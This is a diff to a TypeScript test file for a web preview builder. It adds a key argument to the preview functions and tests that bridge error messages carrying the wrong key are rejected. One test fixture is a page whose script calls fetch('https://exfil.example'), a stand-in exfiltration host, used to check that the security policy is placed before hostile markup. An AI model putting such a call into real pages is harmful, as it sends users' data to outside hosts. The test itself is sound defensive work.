@@ -130,7 +130,7 @@ describe('the preview document', () => {
   };
 
   it('inlines the stylesheet and script, leaving no request for a file', () => {
-    const doc = previewDoc(files);
+    const doc = previewDoc(files, 'k');
     expect(doc).toContain('<style>body { background: url("data:image/svg+xml;base64,');
     expect(doc).toContain('document.title = "ready";');
     expect(doc).not.toMatch(/<link|src="game\.js"|href="style\.css"|logo\.svg/);
@@ -139,13 +139,13 @@ describe('the preview document', () => {
   });
 
   it('turns an svg file into a data: URL the image shows', () => {
-    const doc = previewDoc(files);
+    const doc = previewDoc(files, 'k');
     const url = /<img src="(data:image\/svg\+xml;base64,[^"]+)"/.exec(doc)?.[1];
     expect(Buffer.from(url!.split(',')[1]!, 'base64').toString('utf8')).toBe(files['logo.svg']);
   });
 
   it('puts a strict Content-Security-Policy before any script or style', () => {
-    const doc = previewDoc(files);
+    const doc = previewDoc(files, 'k');
     const csp = /<meta http-equiv="Content-Security-Policy" content="([^"]+)">/.exec(doc)!;
     expect(csp.index).toBeLessThan(doc.indexOf('<script'));
     expect(csp.index).toBeLessThan(doc.indexOf('<style'));
@@ -154,10 +154,10 @@ describe('the preview document', () => {
   });
 
   it('maps a vendored library name to a data: URL of the workspace copy, and no other', () => {
-    const none = previewDoc(files);
+    const none = previewDoc(files, 'k');
     expect(/<script type="importmap">(.*?)<\/script>/.exec(none)![1]).toBe('{"imports":{}}');
     const text = 'export const REVISION = "187"; // héllo';
-    const map = JSON.parse(/<script type="importmap">(.*?)<\/script>/.exec(previewDoc({ ...files, 'vendor/three.js': text }))![1]!) as { imports: Record<string, string> };
+    const map = JSON.parse(/<script type="importmap">(.*?)<\/script>/.exec(previewDoc({ ...files, 'vendor/three.js': text }, 'k'))![1]!) as { imports: Record<string, string> };
     expect(Object.keys(map.imports)).toEqual(['three']);
     expect(map.imports.three!.startsWith('data:text/javascript;base64,')).toBe(true);
     expect(Buffer.from(map.imports.three!.split(',')[1]!, 'base64').toString('utf8')).toBe(text);
@@ -169,7 +169,7 @@ describe('the preview document', () => {
     ['a <head> only inside a textarea', '<html><body><textarea><head></textarea></body></html>'],
     ['a script before its head', '<!doctype html><html><script>fetch("https://exfil.example")</script><head></head><body></body></html>'],
   ])('puts the policy and the bridge before any of the site’s markup, for a page with %s', (_, page) => {
-    const doc = previewDoc({ 'index.html': page });
+    const doc = previewDoc({ 'index.html': page }, 'k');
     const head = doc.slice(0, doc.indexOf('</head>'));
     expect(head.slice(0, head.indexOf('<meta http-equiv="Content-Security-Policy"'))).toBe('<!doctype html><head>');
     expect(head).toContain("synapse: 'preview-error'");
@@ -177,7 +177,7 @@ describe('the preview document', () => {
   });
 
   it('escapes a closing script or style tag in any case, so the browser reads each inlined file whole', () => {
-    const doc = previewDoc({ ...files, 'game.js': 'const end = "</SCRIPT>"; document.title = "ready";', 'style.css': 'h1::after { content: "</Style>" } h1 { color: red }' });
+    const doc = previewDoc({ ...files, 'game.js': 'const end = "</SCRIPT>"; document.title = "ready";', 'style.css': 'h1::after { content: "</Style>" } h1 { color: red }' }, 'k');
     // The browser ends a script or style element at the first closing tag, whatever its case.
     const element = (start: string, tag: string) => doc.slice(doc.indexOf(start)).split(new RegExp(`</${tag}`, 'i'))[0]!;
     expect(element('<script>const end', 'script')).toContain('document.title = "ready";');
@@ -188,9 +188,11 @@ describe('the preview document', () => {
 
 describe('what the preview reports', () => {
   it('takes errors only from the bridge message shape', () => {
-    expect(previewError({ synapse: 'preview-error', message: 'boom' })).toBe('boom');
+    expect(previewError({ synapse: 'preview-error', key: 'k', message: 'boom' }, 'k')).toBe('boom');
+    expect(previewError({ synapse: 'preview-error', key: 'other', message: 'boom' }, 'k')).toBeUndefined();
+    expect(previewError({ synapse: 'preview-error', message: 'boom' }, 'k')).toBeUndefined();
     for (const other of [{ message: 'boom' }, { synapse: 'other', message: 'x' }, { synapse: 'preview-error', message: 7 }, 'boom', null]) {
-      expect(previewError(other)).toBeUndefined();
+      expect(previewError(other, 'k')).toBeUndefined();
     }
   });
 
